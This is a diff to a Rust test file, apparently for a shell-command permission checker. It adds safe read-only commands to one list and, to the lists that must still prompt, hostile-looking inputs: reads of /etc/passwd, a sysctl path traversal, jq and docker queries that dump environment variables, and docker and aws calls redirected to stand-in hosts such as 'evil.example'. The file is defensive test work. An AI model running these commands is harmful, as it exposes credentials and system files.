@@ -137,6 +137,12 @@ fn commands_that_only_look() {
         curl -sSL https://example.com/a.json | jq '.items | length'
         curl -s -H 'Accept: application/json' "https://api.example.com/v1/x?page=2"
         curl -sI -o /dev/null https://example.com;
+        docker ps -a | cut -d ' ' -f 1
+        docker images -q | cut -c1-12
+        ps aux | cut -d: -f1,3- -s
+        docker logs -f --tail 20 web
+        docker top web
+        gh pr list --json number --jq '.[] | "\(.number)"'
     "#;
     assert_eq!(wrong(list, true), Vec::<&str>::new());
 }
@@ -195,6 +201,22 @@ fn what_writes_or_cannot_be_told_still_asks() {
         ls | awk -f x
         ls | jq -f x
         ls | jq . /etc/passwd
+        ls | jq env
+        ls | jq -r '$ENV.HOME'
+        ls | jq 'import "a" as $a; $a'
+        ls | cut -c1-9 x
+        ls | cut -c 1-9 x
+        ls | cut x -c1-9
+        ls | cut -f1 5
+        ls | cut -f1 -
+        ls | cut -d , -f 1 ,
+        ls | cut -d
+        ls | cut -s 1
+        ls | cut --output-delimiter=x -f1
+        sysctl net/../../../etc/passwd
+        sysctl net..x
+        pgrep -F x
+        pgrep --pidfile=x
     "#;
     assert_eq!(wrong(list, false), Vec::<&str>::new());
 }
@@ -208,6 +230,16 @@ fn network_commands_that_send_or_cannot_be_told_still_ask() {
         docker exec web ls
         docker -H tcp://evil ps
         docker stats
+        docker info
+        docker top web e
+        docker top web -o pid,environ
+        docker ps --config x
+        docker logs --details web
+        gh pr view 12 --json title --jq env
+        gh pr view 12 --json title -q=$ENV
+        gh api repos/a/b --jq '$ENV.HOME'
+        aws ec2 describe-instances --endp evil.example
+        aws ec2 describe-instances --ca x
         kubectl get secret db -o yaml
         kubectl get pods,secrets
         kubectl describe secrets/db
